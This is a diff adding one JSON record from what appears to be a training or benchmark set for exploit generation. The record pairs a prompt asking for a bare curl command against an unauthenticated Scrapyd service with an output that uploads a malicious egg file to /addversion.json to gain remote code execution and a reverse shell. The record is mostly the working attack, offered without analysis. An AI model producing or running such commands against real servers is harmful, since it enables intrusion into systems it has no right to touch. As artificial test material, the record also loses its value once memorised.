@@ -1,0 +1,22 @@
+{
+  "cve_id": "scrapyd-unacc",
+  "service": "scrapy",
+  "version": "unknown",
+  "input": "Generate an HTTP exploit command for the following vulnerability.\n\nCVE: scrapyd-unacc\nService: scrapy\nVersion: unknown\nVulnerability type: rce\nVulnerable endpoint: /addversion.json\nVulnerable parameter: egg parameter in the addversion.json endpoint\nExploitation mechanism: The vulnerability arises due to improper handling of uploaded egg files, allowing execution of arbitrary code.\nRequired encoding technique: \nHTTP method: POST\nPayload type: body\nTarget: http://TARGET:8080\nExpected success indicator: Reverse shell is available\n\nGenerate ONLY the curl command. Replace the actual IP with TARGET. No explanation.",
+  "output": "curl http://TARGET:8080/addversion.json -F project=evil -F version=r01 -F egg=@evil.egg",
+  "primitives": {
+    "vuln_type": "rce",
+    "vulnerable_parameter": "egg parameter in the addversion.json endpoint",
+    "vulnerable_endpoint": "/addversion.json",
+    "mechanism": "The vulnerability arises due to improper handling of uploaded egg files, allowing execution of arbitrary code.",
+    "encoding_technique": "",
+    "http_method": "POST",
+    "requires_auth": false,
+    "payload_type": "body",
+    "success_condition": "Reverse shell is available",
+    "service_fingerprint": ""
+  },
+  "exploit_type": "rce",
+  "source": "vulhub",
+  "quality_score": 0.9
+}
